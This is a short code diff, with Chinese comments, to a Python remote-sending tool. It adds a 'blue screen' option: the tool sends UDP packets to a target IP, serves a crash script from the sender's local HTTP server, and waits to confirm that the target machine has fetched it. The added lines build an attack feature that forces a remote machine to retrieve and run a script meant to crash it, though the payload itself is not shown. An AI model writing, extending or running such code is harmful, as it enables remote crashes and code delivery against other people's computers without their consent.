@@ -1,5 +1,6 @@
 """远程发送的公共参数、组合发送与终端结果输出。"""
 
+from app.packets import blue_screen as packets_blue_screen
 from app.shared.logs import cli as cli_log
 from app.system.net.udp import send_tracked
 
@@ -122,6 +123,8 @@ def run_send(arguments):
                 arguments.t,
             ),
         )
+        if getattr(arguments, "e", "") == "b":
+            log.debug("蓝屏载荷", "发送", packets_blue_screen.payload_hint())
         outcome = send_tracked(
             send_list,
             arguments.ip,
@@ -131,6 +134,12 @@ def run_send(arguments):
             report=print,
         )
         print_delivery(outcome)
+        if getattr(arguments, "e", "") == "b":
+            # 脚本挂在本机 HTTP 服务上，进程退出前要留时间给目标取回。
+            if packets_blue_screen.wait_for_blue_screen():
+                print("目标已取回蓝屏脚本")
+            else:
+                print("等待目标取回蓝屏脚本超时，请确认目标能访问本机的临时端口")
     else:
         raise ValueError(
             "请使用 remote message、remote command 或 remote device 子命令"
